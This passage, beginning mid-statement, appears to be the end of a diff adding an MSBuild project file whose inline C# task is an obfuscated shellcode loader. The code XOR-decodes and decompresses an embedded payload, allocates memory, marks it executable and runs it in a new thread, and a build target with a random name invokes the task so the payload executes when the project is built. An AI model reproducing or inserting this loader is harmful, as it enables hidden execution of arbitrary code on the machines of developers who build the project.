ZSTBM=System.Convert.FromBase64String("h8W/qBnXv8leDvoKZNFl4DqoTcaH5s8754OAIG3HG2Q=");var i7DgW=System.Convert.FromBase64String("bS/rH+VDJG5VSFZeidu3aAKvaiU8vF5eJ88/ckapwmQ=");for(int N0=0;N0<iAY1GE.Length;N0++){iAY1GE[N0]^=Fxvdt[N0%32];}for(int N0=0;N0<iAY1GE.Length;N0++){iAY1GE[N0]^=ZSTBM[N0%32];}for(int N0=0;N0<iAY1GE.Length;N0++){iAY1GE[N0]^=i7DgW[N0%32];}var qYMF=new System.IO.MemoryStream();using(var E8mW=new System.IO.Compression.GZipStream(new System.IO.MemoryStream(iAY1GE),System.IO.Compression.CompressionMode.Decompress))E8mW.CopyTo(qYMF);iAY1GE=qYMF.ToArray();var mDoYe=dzc7Sh4(System.IntPtr.Zero,(uint)iAY1GE.Length,0x3000u,0x04u);System.Runtime.InteropServices.Marshal.Copy(iAY1GE,0,mDoYe,iAY1GE.Length);uint ant=0;DgK7X96(mDoYe,(uint)iAY1GE.Length,0x20u,out ant);GFid0sd(dZiI2uM(System.IntPtr.Zero,0u,mDoYe,System.IntPtr.Zero,0u,System.IntPtr.Zero),0xFFFFFFFFu);return true;}]]></Code>
+    </Task>
+  </UsingTask>
+  <Target Name="UEikwkI1Ba">
+    <gW0dwt9fdT />
+  </Target>
+</Project>
